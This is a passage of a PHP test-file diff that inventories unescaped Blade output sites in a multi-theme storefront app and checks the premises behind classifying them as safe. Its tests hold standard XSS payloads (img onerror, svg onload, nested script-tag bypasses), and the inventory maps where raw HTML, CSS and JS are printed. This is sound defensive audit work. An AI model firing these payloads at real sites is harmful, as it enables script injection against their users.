+        'resources/views/components/product-card.blade.php :: \\App\\Models\\Product::productSalesPage( $store->slug, $product->id, false)' => 'V',
+        'resources/views/components/product-card.blade.php :: storefront_webp_source($product->cover_image_path, \\App\\Support\\Storefront\\StorefrontImageSizes::PRODUCT_CARD, $product->store_id)' => 'E',
+        'resources/views/components/ss/chip.blade.php :: $ssChipStyle' => 'S',
+        'resources/views/customer/grid.blade.php :: json_encode($ssFilterLabels, JSON_UNESCAPED_UNICODE)' => 'J',
+        'resources/views/customer/index.blade.php :: json_encode($ssFilterLabels, JSON_UNESCAPED_UNICODE)' => 'J',
+        'resources/views/dashboard.blade.php :: QrCode::generate($theme_url)' => 'L',
+        'resources/views/dashboard.blade.php :: json_encode($theme_url)' => 'J',
+        'resources/views/email/common_email_template.blade.php :: $content' => 'R',
+        'resources/views/email/common_email_template.blade.php :: $mail_header' => 'R',
+        'resources/views/finance/index.blade.php :: json_encode($currentSearchValue, JSON_HEX_TAG | JSON_HEX_AMP | JSON_HEX_APOS | JSON_HEX_QUOT)' => 'J',
+        'resources/views/finance/index.blade.php :: json_encode($currentSearchValueHtml, JSON_HEX_TAG | JSON_HEX_AMP | JSON_HEX_APOS | JSON_HEX_QUOT)' => 'J',
+        'resources/views/front_end/Auth/forgot-password.blade.php :: $themeSettings[\'forgot_password_back_description\'] ?? __(\'Remember your password?\')' => 'T',
+        'resources/views/front_end/Auth/forgot-password.blade.php :: $themeSettings[\'forgot_password_description\'] ?? __(\'Enter your email to receive a password reset link.\')' => 'T',
+        'resources/views/front_end/Auth/login.blade.php :: $themeSettings[\'login_description\'] ?? __(\'Welcome back! Sign in to your account to continue.\')' => 'T',
+        'resources/views/front_end/Auth/login.blade.php :: $themeSettings[\'login_register_description\'] ?? __("Don\'t have an account?")' => 'T',
+        'resources/views/front_end/Auth/register.blade.php :: $themeSettings[\'register_description\'] ?? __(\'Join FreshMart for a seamless shopping experience\')' => 'T',
+        'resources/views/front_end/Auth/register.blade.php :: $themeSettings[\'register_login_description\'] ?? __(\'Already have an account?\')' => 'T',
+        'resources/views/front_end/Auth/register.blade.php :: $themeSettings[\'register_terms\'] ?? ""' => 'T',
+        'resources/views/front_end/Auth/reset-password.blade.php :: $themeSettings[\'reset_password_description\'] ?? __(\'Enter your email to receive a password reset link.\')' => 'T',
+        'resources/views/front_end/common/checkout/checkout_form.blade.php :: $page_json->checkout_page->section->button->text ?? __(\'Back to Shop\')' => 'T',
+        'resources/views/front_end/common/checkout/checkout_form.blade.php :: $page_json->checkout_page->section->title->text ?? __(\'Checkout\')' => 'T',
+        'resources/views/front_end/common/offer.blade.php :: \\App\\Models\\Product::getProductPrice($item, $store)' => 'V',
+        'resources/views/front_end/hooks/product_price.blade.php :: currency_format_with_sym(0, $store->id)' => 'E',
+        'resources/views/front_end/hooks/product_price.blade.php :: currency_format_with_sym(\\App\\Models\\Product::ProductPrice($slug, $product->id,$product->variant_id,$product->price), $store->id)' => 'E',
+        'resources/views/front_end/hooks/product_price.blade.php :: currency_format_with_sym(\\App\\Models\\Product::ProductPrice($slug, $product->id,$product->variant_id,$product->sale_price), $store->id)' => 'E',
+        'resources/views/front_end/hooks/product_price.blade.php :: currency_format_with_sym(\\App\\Models\\Product::ProductPrice($slug, $product->id,$product->variant_id,($product->sale_price ?? $product->price)), $store->id)' => 'E',
+        'resources/views/front_end/jQueryRoute.blade.php :: $storejs' => 'C',
+        'resources/views/front_end/layouts/app.blade.php :: $script' => 'C',
+        'resources/views/front_end/layouts/app.blade.php :: $storecss ?? \'\'' => 'C',
+        'resources/views/front_end/layouts/app.blade.php :: metaKeywordSetting($metakeyword ?? null,$metadesc ?? null,$metaimage ?? null,$slug)' => 'E',
+        'resources/views/front_end/pages/about.blade.php :: $abouts_counter->content' => 'T',
+        'resources/views/front_end/pages/about.blade.php :: $abouts_counter->content ?? __("Brand Partners")' => 'T',
+        'resources/views/front_end/pages/about.blade.php :: $themeSettings[\'abouts_us_full_description\'] ?? __("We believe everyone deserves access to high-quality, cutting-edge technology built with sustainable manufacturing practices. Our mission is to make premium electronics more accessible while supporting ethical manufacturers and reducing environmental impact.")' => 'T',
+        'resources/views/front_end/pages/about.blade.php :: $themeSettings[\'abouts_us_full_description_second\'] ?? __("At the heart of everything we do is a passion for creating smarter, more sustainable technology solutions that elevate everyday life. We’re redefining what it means to own electronics by focusing on innovation, accessibility, and environmental responsibility.")' => 'T',
+        'resources/views/front_end/pages/account.blade.php :: $themeSettings[\'account_dashboard_description\'] ?? \'\'' => 'T',
+        'resources/views/front_end/pages/account.blade.php :: $themeSettings[\'account_detail_pwd_note\'] ?? \'\'' => 'T',
+        'resources/views/front_end/pages/article.blade.php :: $blog->content' => 'R',
+        'resources/views/front_end/pages/article.blade.php :: $blog->short_description ?? "It is a long established fact that a reader will be distracted by the readable content of a page when looking at its layout."' => 'R',
+        'resources/views/front_end/pages/article.blade.php :: $blog->short_description ?? \'Beginner\\\'s Guide to Keeping Fruits and Veggies Fresh\'' => 'R',
+        'resources/views/front_end/pages/cart-list-sidebar.blade.php :: \\App\\Models\\Product::ManageCartPrice($product, $store)' => 'V',
+        'resources/views/front_end/pages/cart-list-sidebar.blade.php :: \\App\\Models\\ProductVariant::variantlist($product->variant_id)' => 'E',
+        'resources/views/front_end/pages/cart-list.blade.php :: \\App\\Models\\Product::ManageCartListPrice($product, $store)' => 'V',
+        'resources/views/front_end/pages/cart-list.blade.php :: \\App\\Models\\ProductVariant::variantlist($product->variant_id)' => 'E',
+        'resources/views/front_end/pages/checkout-cart-list.blade.php :: \\App\\Models\\Product::ManageCheckoutPrice($product, $store)' => 'V',
+        'resources/views/front_end/pages/checkout-cart-list.blade.php :: \\App\\Models\\ProductVariant::variantlist($product->variant_id)' => 'E',
+        'resources/views/front_end/pages/contact.blade.php :: $themeSettings[\'contact_us_map_location\']' => 'T',
+        'resources/views/front_end/pages/error.blade.php :: $themeSettings[\'error_description\'] ?? __("We couldn\'t find the page you\'re looking for. The page may have moved, or it might no longer be available.")' => 'T',
+        'resources/views/front_end/pages/order-complete.blade.php :: $themeSettings[\'order_cmp_description\'] ?? __("Your order has been successfully processed! We\'ve sent you an email confirmation. Our team will reach out if we need any additional information.")' => 'T',
+        'resources/views/front_end/pages/order-detail.blade.php :: \\App\\Models\\ProductVariant::variantlist($item[\'variant_id\'])' => 'E',
+        'resources/views/front_end/pages/order_list_filter.blade.php :: \\App\\Models\\ProductVariant::variantlist($product[\'variant_id\'])' => 'E',
+        'resources/views/front_end/pages/page.blade.php :: $page->page_content' => 'R',
+        'resources/views/front_end/pages/privacy-policy.blade.php :: $section->summernote ?? \'\'' => 'R',
+        'resources/views/front_end/pages/privacy-policy.blade.php :: $themeSettings[\'privacy_policy_note\'] ?? __(\'This Privacy Policy explains how we collect, use, and protect your personal information.\')' => 'T',
+        'resources/views/front_end/pages/product-detail.blade.php :: $product->description' => 'R',
+        'resources/views/front_end/pages/product-detail.blade.php :: \\App\\Models\\Product::ProductcardButton($slug, $product)' => 'V',
+        'resources/views/front_end/pages/product-detail.blade.php :: \\App\\Models\\Product::getProductPrice($product, $store)' => 'V',
+        'resources/views/front_end/pages/product-detail.blade.php :: storefront_webp_source($item->image_path, \\App\\Support\\Storefront\\StorefrontImageSizes::PRODUCT_MAIN, $product->store_id)' => 'E',
+        'resources/views/front_end/pages/product-detail.blade.php :: storefront_webp_source($item->image_path, \\App\\Support\\Storefront\\StorefrontImageSizes::PRODUCT_THUMBNAIL, $product->store_id)' => 'E',
+        'resources/views/front_end/pages/product-detail.blade.php :: storefront_webp_source($product->cover_image_path, \\App\\Support\\Storefront\\StorefrontImageSizes::PRODUCT_MAIN, $product->store_id)' => 'E',
+        'resources/views/front_end/pages/product-detail.blade.php :: storefront_webp_source($product->cover_image_path, \\App\\Support\\Storefront\\StorefrontImageSizes::PRODUCT_THUMBNAIL, $product->store_id)' => 'E',
+        'resources/views/front_end/pages/refund_order.blade.php :: \\App\\Models\\Product::ManageProductPrice($item, $store)' => 'V',
+        'resources/views/front_end/pages/refund_order.blade.php :: \\App\\Models\\ProductVariant::variantlist($item[\'variant_id\'])' => 'E',
+        'resources/views/front_end/pages/terms-condition.blade.php :: $item->summernote ?? \'\'' => 'R',
+        'resources/views/front_end/pages/track-order.blade.php :: $themeSettings[\'track_form_description\'] ?? \'\'' => 'T',
+        'resources/views/front_end/sections/order_detail.blade.php :: \\App\\Models\\Product::ManageProductPrice($item, $store)' => 'V',
+        'resources/views/front_end/sections/order_view.blade.php :: json_encode($order[\'product\'])' => 'J',
+        'resources/views/front_end/theme_common_table.blade.php :: $product->detail' => 'R',
+        'resources/views/front_end/theme_common_table.blade.php :: $product->specification' => 'R',
+        'resources/views/layouts/app.blade.php :: isset($setting[\'storecss\']) ? $setting[\'storecss\'] : \'\'' => 'C',
+        'resources/views/layouts/app.blade.php :: isset($setting[\'storejs\']) ? $setting[\'storejs\'] : \'\'' => 'C',
+        'resources/views/marketplace/pricing.blade.php :: NoCaptcha::display()' => 'L',
+        'resources/views/marketplace/pricing.blade.php :: NoCaptcha::renderJs()' => 'L',
+        'resources/views/order/shippinglabel.blade.php :: DNS1D::getBarcodeHTML($order[\'order_id\'], \'C128\')' => 'L',
+        'resources/views/order/show.blade.php :: $admin_payment_setting[\'bank_transfer\']' => 'R',
+        'resources/views/partision/sidebar.blade.php :: getMenu()' => 'V',
+        'resources/views/partision/sidebar.blade.php :: getSideMenu()' => 'V',
+        'resources/views/payment/khalti.blade.php :: json_encode(config(\'app.url\'))' => 'J',
+        'resources/views/plans/index.blade.php :: strip_tags($plan->description)' => 'S',
+        'resources/views/plans/stripe.blade.php :: $admin_payments_details[\'bank_transfer\']' => 'R',
+        'resources/views/plans/stripe.blade.php :: $admin_payments_details[\'stripe_publishable_key\']' => 'S',
+        'resources/views/plans/stripe.blade.php :: app()->getLocale()' => 'S',
+        'resources/views/plans/stripe.blade.php :: json_encode(config(\'app.url\'))' => 'J',
+        'resources/views/platform/contact.blade.php :: $detail[\'lines\'] ? nl2br(e($detail[\'value\'])) : e($detail[\'value\'])' => 'E',
+        'resources/views/platform/docs/article.blade.php :: $html' => 'E',
+        'resources/views/pos/create.blade.php :: $details[\'customer\'][\'details\']' => 'E',
+        'resources/views/pos/create.blade.php :: $details[\'customer\'][\'shippdetails\']' => 'E',
+        'resources/views/pos/create.blade.php :: $details[\'user\'][\'details\']' => 'E',
+        'resources/views/pos/create.blade.php :: $value[\'tax\']' => 'E',
+        'resources/views/pos/printview.blade.php :: $details[\'user\'][\'details\']' => 'E',
+        'resources/views/pos/printview.blade.php :: $value[\'tax\']' => 'E',
+        'resources/views/pos/printview.blade.php :: isset($details[\'customer\'][\'name\']) ? \'\' : $details[\'customer\'][\'details\']' => 'E',
+        'resources/views/pos/printview.blade.php :: isset($details[\'store\'][\'details\']) ? \'Store Name: \' . $details[\'store\'][\'details\'] : \'\'' => 'E',
+        'resources/views/product/create.blade.php :: $category[\'name\']' => 'E',
+        'resources/views/product/edit.blade.php :: $cat[\'name\']' => 'E',
+        'resources/views/reports/order_country_Report.blade.php :: json_encode($formattedData)' => 'J',
+        'resources/views/superadmin/dashboard.blade.php :: json_encode($chartData[\'data\'])' => 'J',
+        'resources/views/superadmin/dashboard.blade.php :: json_encode($chartData[\'label\'])' => 'J',
+        'resources/views/testimonial/create.blade.php :: $category[\'name\']' => 'E',
+        'resources/views/testimonial/edit.blade.php :: $cat[\'name\']' => 'E',
+        'resources/views/theme_analytic.blade.php :: json_encode($browserarray[\'data\'])' => 'J',
+        'resources/views/theme_analytic.blade.php :: json_encode($browserarray[\'label\'])' => 'J',
+        'resources/views/theme_analytic.blade.php :: json_encode($chartData[\'data\'])' => 'J',
+        'resources/views/theme_analytic.blade.php :: json_encode($chartData[\'label\'])' => 'J',
+        'resources/views/theme_analytic.blade.php :: json_encode($chartData[\'unique_data\'])' => 'J',
+        'resources/views/theme_analytic.blade.php :: json_encode($devicearray[\'data\'])' => 'J',
+        'resources/views/theme_analytic.blade.php :: json_encode($devicearray[\'label\'])' => 'J',
+        'resources/views/theme_analytic.blade.php :: json_encode($platformarray[\'data\'])' => 'J',
+        'resources/views/theme_analytic.blade.php :: json_encode($platformarray[\'label\'])' => 'J',
+        'resources/views/theme_customize/customize.blade.php :: $settings[$json_setting["key"] . "_" . $fields["key"]] ?? ""' => 'T',
+        'resources/views/theme_customize/customize.blade.php :: isset($settings[$json_setting[\'key\'] . \'_\' . $fields[\'key\']]) ? $settings[$json_setting[\'key\'] . \'_\' . $fields[\'key\']] : ""' => 'T',
+        'resources/views/theme_customize/customize.blade.php :: isset($settings[\'announce_bar_repeater\']) ? $settings[\'announce_bar_repeater\'] : \'\'' => 'T',
+        'resources/views/vendor/installer/layouts/master-update.blade.php :: json_encode([\'csrfToken\' => csrf_token()])' => 'J',
+        'resources/views/vendor/installer/layouts/master.blade.php :: json_encode([\'csrfToken\' => csrf_token()])' => 'J',
+        'themes/greentic/views/components/blog-card.blade.php :: $blog->short_description' => 'R',
+        'themes/greentic/views/components/blog-card.blade.php :: $themeSettings[\'blog_button_text\'] ?? __(\'Read More\')' => 'T',
+        'themes/greentic/views/components/product-card.blade.php :: \\App\\Models\\Product::ProductcardButton($store->slug, $product)' => 'V',
+        'themes/greentic/views/components/product-card.blade.php :: \\App\\Models\\Product::actionLinks( $store, $product)' => 'V',
+        'themes/greentic/views/components/product-card.blade.php :: \\App\\Models\\Product::getProductPrice($product, $store)' => 'V',
+        'themes/greentic/views/components/product-card.blade.php :: \\App\\Models\\Product::productSalesPage( $store->slug, $product->id, false)' => 'V',
+        'themes/greentic/views/components/product-card.blade.php :: storefront_webp_source($product->cover_image_path, \\App\\Support\\Storefront\\StorefrontImageSizes::PRODUCT_CARD, $product->store_id)' => 'E',
+        'themes/greentic/views/components/product-card.blade.php :: strip_tags($product->description)' => 'S',
+        'themes/greentic/views/front_end/common/offer.blade.php :: $themeSettings[\'offer_title\'] ?? __(\'Limited Time Offer\')' => 'T',
+        'themes/greentic/views/front_end/common/offer.blade.php :: \\App\\Models\\Product::getProductPrice($item, $store)' => 'V',
+        'themes/greentic/views/front_end/common/product_slider.blade.php :: \\App\\Models\\Product::ProductcardButton($slug, $product)' => 'V',
+        'themes/greentic/views/front_end/common/product_slider.blade.php :: \\App\\Models\\Product::actionLinks( $store, $product)' => 'V',
+        'themes/greentic/views/front_end/common/product_slider.blade.php :: \\App\\Models\\Product::getProductPrice($product, $store)' => 'V',
+        'themes/greentic/views/front_end/common/product_slider.blade.php :: strip_tags($product->description)' => 'S',
+        'themes/greentic/views/front_end/common/sale.blade.php :: $themeSettings[\'more_offer_button\'] ?? __(\'Shop the Sale\')' => 'T',
+        'themes/greentic/views/front_end/common/sale.blade.php :: $themeSettings[\'more_offer_content\'] ?? __(\'Get up to 40% off on selected electronics and free shipping on all orders over $100.\')' => 'T',
+        'themes/greentic/views/front_end/common/subscribe.blade.php :: $themeSettings[\'newsletter_button_text\'] ?? __(\'Subscribe\')' => 'T',
+        'themes/greentic/views/front_end/common/subscribe.blade.php :: $themeSettings[\'newsletter_sub_title\'] ?? __(\'Subscribe to get exclusive offers recipes, and health tips delivered to your inbox.\')' => 'T',
+        'themes/greentic/views/front_end/common/subscribe.blade.php :: $themeSettings[\'newsletter_title\'] ?? __(\'Join Our Newsletter\')' => 'T',
+        'themes/greentic/views/front_end/layouts/app.blade.php :: $admin_css' => 'C',
+        'themes/greentic/views/front_end/layouts/app.blade.php :: $admin_js' => 'C',
+        'themes/greentic/views/front_end/layouts/app.blade.php :: $message' => 'F',
+        'themes/greentic/views/front_end/layouts/app.blade.php :: $script' => 'C',
+        'themes/greentic/views/front_end/layouts/app.blade.php :: metaKeywordSetting($metakeyword ?? null,$metadesc ?? null,$metaimage ?? null,$slug)' => 'E',
+        'themes/greentic/views/front_end/partison/footer.blade.php :: $themeSettings[\'footer_description\'] ?? \'\'' => 'T',
+        'themes/greentic/views/main_file.blade.php :: $slider_repeater[\'big_text\'] ?? \'\'' => 'T',
+        'themes/greentic/views/main_file.blade.php :: $slider_repeater[\'content\'] ?? \'\'' => 'T',
+        'themes/greentic/views/main_file.blade.php :: $slider_repeater[\'small_text\'] ?? \'\'' => 'T',
+        'themes/greentic/views/main_file.blade.php :: $themeSettings[\'article_title\'] ?? __(\'Latest from Our Blog\')' => 'T',
+        'themes/greentic/views/main_file.blade.php :: $themeSettings[\'bestseller_product_title\'] ?? __(\'bestseller product\')' => 'T',
+        'themes/greentic/views/main_file.blade.php :: $themeSettings[\'category_title\'] ?? __(\'Product Categories\')' => 'T',
+        'themes/greentic/views/main_file.blade.php :: $themeSettings[\'featured_product_title\'] ?? __(\'Featured Product\')' => 'T',
+        'themes/greentic/views/main_file.blade.php :: $themeSettings[\'logos_title\'] ?? __(\'Trusted By Leading Brands\')' => 'T',
+        'themes/greentic/views/main_file.blade.php :: $themeSettings[\'more_offer_sub_title\'] ?? __(\'Big Deals trending of Week & fresh products\')' => 'T',
+        'themes/greentic/views/main_file.blade.php :: $themeSettings[\'testimonial_title\'] ?? __(\'What Our Customers Say\')' => 'T',
+        'themes/greentic/views/main_file.blade.php :: $themeSettings[\'top_category_title\'] ?? __(\'Shop Our Collections\')' => 'T',
+        'themes/stylique/views/components/blog-card.blade.php :: $blog->short_description' => 'R',
+        'themes/stylique/views/components/product-card.blade.php :: \\App\\Models\\Product::ProductcardButton($store->slug, $product)' => 'V',
+        'themes/stylique/views/components/product-card.blade.php :: \\App\\Models\\Product::actionLinks( $store, $product)' => 'V',
+        'themes/stylique/views/components/product-card.blade.php :: \\App\\Models\\Product::getProductPrice($product, $store)' => 'V',
+        'themes/stylique/views/components/product-card.blade.php :: \\App\\Models\\Product::productSalesPage( $store->slug, $product->id, false)' => 'V',
+        'themes/stylique/views/components/product-card.blade.php :: storefront_webp_source($product->cover_image_path, \\App\\Support\\Storefront\\StorefrontImageSizes::PRODUCT_CARD, $product->store_id)' => 'E',
+        'themes/stylique/views/front_end/layouts/app.blade.php :: $admin_css' => 'C',
+        'themes/stylique/views/front_end/layouts/app.blade.php :: $admin_js' => 'C',
+        'themes/stylique/views/front_end/layouts/app.blade.php :: $message' => 'F',
+        'themes/stylique/views/front_end/layouts/app.blade.php :: $script' => 'C',
+        'themes/stylique/views/front_end/layouts/app.blade.php :: $storecss' => 'C',
+        'themes/stylique/views/front_end/layouts/app.blade.php :: metaKeywordSetting($metakeyword ?? null,$metadesc ?? null,$metaimage ?? null,$slug)' => 'E',
+        'themes/stylique/views/front_end/pages/bestseller.blade.php :: $themeSettings[\'bestseller_title\'] ?? \'Explore Our Products\'' => 'T',
+        'themes/stylique/views/front_end/partison/footer.blade.php :: $themeSettings[\'footer_description\']' => 'T',
+        'themes/stylique/views/front_end/partison/header.blade.php :: \\App\\Models\\Wishlist::WishCount()' => 'S',
+        'themes/stylique/views/main_file.blade.php :: $slider_repeater[\'big_text\'] ?? __(\'Step Into a World of Effortless Elegance\')' => 'T',
+        'themes/stylique/views/main_file.blade.php :: $slider_repeater[\'content\'] ?? __(\'Simple cuts. Solid tones. Elevated basics. Our mens lineup is designed for effortless dressing with a modern edge.\')' => 'T',
+        'themes/stylique/views/main_file.blade.php :: $stars' => 'S',
+        'themes/stylique/views/main_file.blade.php :: $themeSettings[\'bestseller_title\'] ?? \'Explore Our Products\'' => 'T',
+        'themes/stylique/views/main_file.blade.php :: $themeSettings[\'blog_sub_title\'] ?? \'Style tips, trend reports, and fashion inspiration\'' => 'T',
+        'themes/stylique/views/main_file.blade.php :: $themeSettings[\'blog_title\'] ?? \'Fashion Blog\'' => 'T',
+        'themes/stylique/views/main_file.blade.php :: $themeSettings[\'category_description\'] ?? \'Explore our diverse range of categories to find exactly what you need.\'' => 'T',
+        'themes/stylique/views/main_file.blade.php :: $themeSettings[\'category_title\'] ?? \'__("Shop by Category")\'' => 'T',
+        'themes/stylique/views/main_file.blade.php :: $themeSettings[\'product_description\'] ?? \'Discover our carefully curated selection of premium fashion items\'' => 'T',
+        'themes/stylique/views/main_file.blade.php :: $themeSettings[\'testimonial_sub_title\'] ?? \'Read testimonials from our satisfied customers around the world.\'' => 'T',
+        'themes/stylique/views/main_file.blade.php :: $themeSettings[\'testimonial_title\'] ?? \'What Our Customers Say\'' => 'T',
+        'themes/techzonix/views/components/blog-card.blade.php :: $blog->short_description' => 'R',
+        'themes/techzonix/views/components/blog-card.blade.php :: $themeSettings[\'blog_button_text\'] ?? __(\'Read More\')' => 'T',
+        'themes/techzonix/views/components/product-card.blade.php :: \\App\\Models\\Product::ProductcardButton($store->slug, $product)' => 'V',
+        'themes/techzonix/views/components/product-card.blade.php :: \\App\\Models\\Product::actionLinks( $store, $product)' => 'V',
+        'themes/techzonix/views/components/product-card.blade.php :: \\App\\Models\\Product::getProductPrice ($product, $store)' => 'V',
+        'themes/techzonix/views/components/product-card.blade.php :: \\App\\Models\\Product::productSalesPage( $store->slug, $product->id, false)' => 'V',
+        'themes/techzonix/views/components/product-card.blade.php :: storefront_webp_source($product->cover_image_path, \\App\\Support\\Storefront\\StorefrontImageSizes::PRODUCT_CARD, $product->store_id)' => 'E',
+        'themes/techzonix/views/front_end/common/offer.blade.php :: \\App\\Models\\Product::getProductPrice($product, $store)' => 'V',
+        'themes/techzonix/views/front_end/common/sale.blade.php :: $themeSettings[\'more_offer_big_text\'] ?? __(\'Summer Sale is Live!\')' => 'T',
+        'themes/techzonix/views/front_end/common/sale.blade.php :: $themeSettings[\'more_offer_button\'] ?? __(\'Shop the Sale\')' => 'T',
+        'themes/techzonix/views/front_end/common/sale.blade.php :: $themeSettings[\'more_offer_content\'] ?? __(\'Get up to 40% off on selected electronics and free shipping on all orders over $100.\')' => 'T',
+        'themes/techzonix/views/front_end/common/service.blade.php :: $service[\'content\'] ?? __(\'On orders over $100\')' => 'T',
+        'themes/techzonix/views/front_end/common/service.blade.php :: $service[\'title\'] ?? __(\'Free Shipping\')' => 'T',
+        'themes/techzonix/views/front_end/common/subscribe.blade.php :: $themeSettings[\'newsletter_sub_title\'] ?? __(\'Subscribe to our newsletter to get updates on our latest offers and tech news.\')' => 'T',
+        'themes/techzonix/views/front_end/common/subscribe.blade.php :: $themeSettings[\'newsletter_title\'] ?? __(\'Stay in the Loop\')' => 'T',
+        'themes/techzonix/views/front_end/layouts/app.blade.php :: $admin_css' => 'C',
+        'themes/techzonix/views/front_end/layouts/app.blade.php :: $admin_js' => 'C',
+        'themes/techzonix/views/front_end/layouts/app.blade.php :: $message' => 'F',
+        'themes/techzonix/views/front_end/layouts/app.blade.php :: $script' => 'C',
+        'themes/techzonix/views/front_end/layouts/app.blade.php :: metaKeywordSetting($metakeyword ?? null,$metadesc ?? null,$metaimage ?? null,$slug)' => 'E',
+        'themes/techzonix/views/front_end/partison/footer.blade.php :: $themeSettings[\'footer_description\'] ?? \'\'' => 'T',
+        'themes/techzonix/views/main_file.blade.php :: $slider_repeater[\'big_text\'] ?? \'\'' => 'T',
+        'themes/techzonix/views/main_file.blade.php :: $slider_repeater[\'content\'] ?? \'\'' => 'T',
+        'themes/techzonix/views/main_file.blade.php :: $themeSettings[\'category_title\'] ?? __(\'Product Categories\')' => 'T',
+        'themes/techzonix/views/main_file.blade.php :: $themeSettings[\'collections_title\'] ?? __(\'Our collections\')' => 'T',
+        'themes/techzonix/views/main_file.blade.php :: $themeSettings[\'logo_title\'] ?? __(\'Trusted By Leading Brands\')' => 'T',
+        'themes/techzonix/views/main_file.blade.php :: $themeSettings[\'product_title\'] ?? __(\'New Arrivals\')' => 'T',
+        'themes/techzonix/views/main_file.blade.php :: $themeSettings[\'testimonial_title\'] ?? __(\'What Our Clients Say Sarah Johnson\')' => 'T',
+    ];
+
+    /** The repository root, computed rather than resolved through the container. */
+    private function root(): string
+    {
+        return dirname(__DIR__, 3);
+    }
+
+    /** @return callable(string): string */
+    private function reader(): callable
+    {
+        return fn (string $relativePath): string => $this->sourceWithoutComments($relativePath);
+    }
+
+    // =============================================================================================
+    //  1. PREMISES -- the scanner can find what it exists for, and cannot be fooled by prose
+    // =============================================================================================
+
+    public function test_the_scanner_sees_every_spelling_it_exists_for(): void
+    {
+        $fixture = <<<'BLADE'
+        <p>{!! $one !!}</p>
+        <p>{!! $two
+               . $three !!}</p>
+        <!-- {!! $four !!} -->
+        <style>x { color: <?= $five ?> }</style>
+        <script>var a = <?php echo $six; ?></script>
+        <p>{{ $escaped }}</p>
+        BLADE;
+
+        $found = array_column(Census::sitesIn('fixture.blade.php', $fixture), 'expr');
+
+        $this->assertSame(['$one', '$two . $three', '$four', '$five', '$six'], $found,
+            'the scanner missed a raw-print spelling, or counted an escaped echo. The HTML comment '
+            . 'is in the list on purpose: Blade compiles inside one, so `<!-- {!! $x !!} -->` runs.');
+    }
+
+    public function test_prose_about_a_raw_print_is_not_a_raw_print(): void
+    {
+        $fixture = <<<'BLADE'
+        {{-- a blade comment mentioning {!! $blade !!} --}}
+        @php
+            /* a php comment mentioning {!! $php !!} and <?= $short ?> */
+            $x = 1;
+        @endphp
+        <p>{!! $real !!}</p>
+        BLADE;
+
+        // Via the stripper the live scan uses, not a private copy of it.
+        file_put_contents($tmp = $this->root() . '/storage/logs/j43-census-fixture.blade.php', $fixture);
+
+        try {
+            $found = array_column(
+                Census::sitesIn('storage/logs/j43-census-fixture.blade.php', $this->sourceWithoutComments('storage/logs/j43-census-fixture.blade.php')),
+                'expr'
+            );
+        } finally {
+            @unlink($tmp);
+        }
+
+        $this->assertSame(['$real'], $found,
+            'the census counted a raw print that only exists in a comment. That is the failure mode '
+            . 'CLAUDE.md §3 records eight times, and it happened here: a `/* */` comment in '
+            . 'components/ss/chip.blade.php explaining that "{!! !!} carries no injection" was '
+            . 'reported as a site with an empty expression.');
+    }
+
+    /**
+     * The premise of the `Form::`/`Html::` safe shape, which covers 1,883 of the 2,357 sites, so an
+     * error here would be the single biggest one available. Executed against the real facade.
+     */
+    public function test_the_form_builder_escapes_what_it_prints(): void
+    {
+        $payload = '"><img src=x onerror=alert(1)>';
+
+        $printed = [
+            'text value' => (string) \Form::text('name', $payload),
+            'textarea body' => (string) \Form::textarea('body', $payload),
+            'label title' => (string) \Form::label('name', $payload),
+            'select option' => (string) \Form::select('pick', ['1' => $payload], null),
+            'an attribute' => (string) \Form::text('name', null, ['data-x' => $payload]),
+        ];
+
+        foreach ($printed as $what => $html) {
+            $this->assertStringNotContainsString('<img', $html,
+                "konekt/html let a payload through in the {$what}, so Census::safeShapes()'s "
+                . 'biggest rule is wrong and 1,883 sites are unclassified');
+        }
+
+        $this->assertStringContainsString('&lt;img', $printed['textarea body'],
+            'premise: the payload reached the output at all');
+    }
+
+    /** The premise of disposition `J`: PHP escapes the solidus, so a value cannot close a script. */
+    public function test_json_encode_cannot_close_a_script_block(): void
+    {
+        $encoded = json_encode(['x' => '</script><img src=x onerror=alert(1)>']);
+
+        $this->assertStringNotContainsString('</script>', (string) $encoded,
+            'json_encode no longer escapes the solidus by default, so every `J` site in the '
+            . 'inventory is a script-block break-out and the disposition is wrong');
+        $this->assertStringContainsString('<\\/script>', (string) $encoded, 'premise');
+    }
+
+    /**
+     * The premise of disposition `S` where the expression is `strip_tags(...)`.
+     *
+     * MEASURED, because the reasoning is not obvious: `strip_tags` removes everything from a `<` to
+     * the next `>`, so a `<` can survive only when no `>` follows it in the string -- and such a
+     * `<` is never followed by a tag name, because the name would have been eaten with it. It does
+     * NOT escape quotes, so this holds in element content (where every `S`/strip_tags site is) and
+     * not in an attribute.
+     */
+    public function test_strip_tags_cannot_leave_a_tag_open(): void
+    {
+        $corpus = [
+            '<img src=x onerror=alert(1)>',
+            '<img src=x onerror=alert(1)',
+            '<<script>script>alert(1)<</script>/script>',
+            '<scr<script>ipt>x</script>',
+            'a < b',
+            'ends with a bracket <',
+            '<svg/onload=alert(1)>',
+        ];
+
+        foreach ($corpus as $input) {
+            $out = strip_tags($input);
+
+            /*
+             * No whitespace is allowed between the bracket and the name, because HTML5's tag-open
+             * state only enters a tag name on an ASCII letter, `!`, `/` or `?` IMMEDIATELY after
+             * the bracket -- anything else is "invalid-first-character-of-tag-name" and the bracket
+             * is emitted as text. The first draft of this assertion allowed `\s*` and failed on
+             * `a < b`, which is prose and not a tag.
+             */
+            $this->assertSame(0, preg_match('/<[a-zA-Z!\/?]/', $out),
+                "strip_tags left something that can open a tag: '{$input}' became '{$out}'");
+        }
+    }
+
+    /**
+     * The premise of `Census::scannableFiles()`'s pre-filter: stripping comments cannot CREATE a
+     * raw print, so a file whose raw bytes hold none can be skipped without reading it.
+     *
+     * The pathological case is asserted rather than dismissed, because it is the only way the
+     * pre-filter could hide a site.
+     */
+    public function test_stripping_cannot_create_a_raw_print(): void
+    {
+        $halves = '{!' . '{{-- a comment between the halves --}}' . '! $x !!}';
+
+        $this->assertSame(0, preg_match('/\{!!|<\?=|<\?php\s+echo\b/i', $halves),
+            'premise: the raw bytes of this fixture really do hold no spelling');
+
+        $found = array_column(Census::sitesIn('fixture.blade.php', (string) preg_replace('/\{\{--.*?--\}\}/s', '', $halves)), 'expr');
+
+        $this->assertSame(['$x'], $found,
+            'premise: and stripping the comment DOES create one, which is why the case is asserted '
+            . 'rather than dismissed');
+
+        /*
+         * AND THE LIMITATION IS CLOSED BY MEASUREMENT, not left as a caveat: every file the
+         * pre-filter skipped is re-read here with its Blade comments removed, and none of them
+         * yields a spelling. A cheap comment regex is used and not the full stripper, because the
+         * ten files in question are the ones the full stripper's own guard refuses.
+         */
+        $skipped = array_values(array_diff(
+            Census::bladeFiles($this->root()),
+            Census::scannableFiles($this->root())
+        ));
+
+        $this->assertNotSame([], $skipped, 'premise: the pre-filter skips something');
+
+        $revealed = [];
+
